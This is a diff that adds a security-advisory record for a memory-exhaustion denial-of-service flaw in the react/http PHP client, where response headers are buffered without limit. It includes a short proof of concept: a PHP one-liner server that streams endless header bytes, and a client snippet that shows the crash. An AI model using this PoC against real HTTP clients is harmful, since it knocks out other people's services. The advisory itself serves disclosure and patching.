@@ -1,0 +1,121 @@
+advisory_id: GHSA-g4f2-2pf3-2pwj
+datasource_id: github_osv/GHSA-g4f2-2pf3-2pwj
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-g4f2-2pf3-2pwj/GHSA-g4f2-2pf3-2pwj.json
+aliases:
+  - CVE-2026-104827
+summary: |
+  react/http: Unbounded HTTP Client Response Header Buffering Leads to Memory Exhaustion DoS
+  ### Summary
+
+  `React\Http\Browser` and its lower-level HTTP stack impose no limit on the size of a response's header section while it is being received. `ClientRequestStream::handleData()` appends every incoming byte to an internal buffer and only scans that buffer for the `\r\n\r\n` (or `\n\n`) terminator, without ever checking its length. A remote server that withholds the terminator and keeps streaming can grow the client's memory without bound until PHP's `memory_limit` is exhausted and the process crashes.
+
+  This is an unauthenticated, network-reachable denial of service against any application that uses `react/http` as a client to fetch untrusted or attacker-influenced URLs, including via redirects.
+
+  ### Details
+
+  `ClientRequestStream::handleData()` is bound directly to the underlying connection's `data` event, so every byte the peer sends is appended with no size check:
+
+  ```php
+  public function handleData($data)
+  {
+      $this->buffer .= $data;
+
+      // buffer until double CRLF (or double LF for compatibility with legacy servers)
+      $eom = \strpos($this->buffer, "\r\n\r\n");
+      $eomLegacy = \strpos($this->buffer, "\n\n");
+      if ($eom !== false || $eomLegacy !== false) {
+  ```
+
+  The only exit from the buffering state is finding the header terminator or a connection close, so until it arrives the buffer grows monotonically for as long as the peer keeps sending.
+
+  The codebase already applies this class of limit elsewhere, but not symmetrically. `RequestHeaderParser` caps incoming **request** headers when acting as a server, and `Transaction::bufferResponse()` caps the response **body**, but only once the header section has already been parsed into a `Response`. Response header reception was the one stage with no limit at all.
+
+  ### PoC
+
+  An HTTP server that sends a valid status line and a partial header, then streams indefinitely without ever terminating the header section:
+
+  ```bash
+  php -r '$s=stream_socket_server("tcp://127.0.0.1:18080"); $c=stream_socket_accept($s); fread($c,8192); fwrite($c,"HTTP/1.1 200 OK\r\nX-Fill: "); while (true) { fwrite($c, str_repeat("A",1048576)); usleep(10000); }'
+  ```
+
+  A client fetching it, with `memory_limit=64M`:
+
+  ```php
+  $browser = new React\Http\Browser();
+  $browser->get("http://127.0.0.1:18080/")->then(
+      function () { echo "ok\n"; },
+      function ($e) { echo get_class($e) . ": " . $e->getMessage() . "\n"; }
+  );
+  ```
+
+  Client memory grows steadily until the process dies with `Allowed memory size ... exhausted` inside `ClientRequestStream::handleData()`.
+
+  ### Impact
+
+  Remotely triggerable, unauthenticated denial of service against any process using `Browser` to fetch from an attacker-controlled, compromised or otherwise untrusted endpoint, including one reached through a redirect. No user interaction and no special privileges are required. Because there is no upper bound on the header buffer, a single cheap connection can drive memory arbitrarily high and crash the process, taking down whatever event loop or worker it was running. Confidentiality and integrity are unaffected; availability is fully impacted for that process.
+impacted_packages:
+  - purl: pkg:composer/react/http
+    affected_versions: vers:composer/>=1.0.0|<=1.11.0
+    fixed_versions: vers:composer/1.11.1
+    affected_packages:
+      - pkg:composer/react/http@1.0.0
+      - pkg:composer/react/http@1.1.0
+      - pkg:composer/react/http@1.2.0
+      - pkg:composer/react/http@1.3.0
+      - pkg:composer/react/http@1.4.0
+      - pkg:composer/react/http@1.5.0
+      - pkg:composer/react/http@1.6.0
+      - pkg:composer/react/http@1.7.0
+      - pkg:composer/react/http@1.8.0
+      - pkg:composer/react/http@1.9.0
+      - pkg:composer/react/http@1.10.0
+      - pkg:composer/react/http@1.11.0
+    fixed_packages:
+      - pkg:composer/react/http@1.11.1
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/reactphp/http
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/reactphp/http
+        commit: 2558622d0b76227c60c61eac8a61572cb6638e8c
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '7.5'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-g4f2-2pf3-2pwj/GHSA-g4f2-2pf3-2pwj.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-770
+references:
+  - url: https://github.com/reactphp/http
+    reference_type:
+    reference_id:
+  - url: https://github.com/reactphp/http/commit/2558622d0b76227c60c61eac8a61572cb6638e8c
+    reference_type:
+    reference_id:
+  - url: https://github.com/reactphp/http/security/advisories/GHSA-g4f2-2pf3-2pwj
+    reference_type:
+    reference_id:
+  - url: https://github.com/reactphp/http/releases/tag/v1.11.1
+    reference_type: other
+    reference_id: v1.11.1
+exploits: []
+status: Published
+date_published: '2026-10-15 20:09:56+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '6.8'
+  risk_score: '3.4'
